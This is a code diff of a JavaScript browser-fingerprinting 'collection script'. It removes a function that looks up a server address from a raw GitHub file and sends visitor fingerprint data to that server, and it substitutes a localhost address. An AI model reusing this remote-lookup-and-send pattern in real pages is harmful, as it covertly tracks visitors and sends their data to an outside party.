@@ -1,22 +1,9 @@
 
 let session_id = generateSessionId();
 let collection = [];
-let host_address = await getHostAddress();	
+let host_address = 'http://localhost:3000';	
 
-async function getHostAddress(){
-	const resp = await fetch("https://raw.githubusercontent.com/Krypt0n36/global-store/refs/heads/main/host", {
-		method: 'GET'
-	})
-	
-	if(resp.ok){
-		const host = await resp.text();
-		console.log("Host address: " + host)
-		sendFingerprint(host);
-		return host;
-	}else{
-		return null;
-	}
-}
+console.log("Collection script started..")
 
 /**
 * Comprehensive browser fingerprinting function
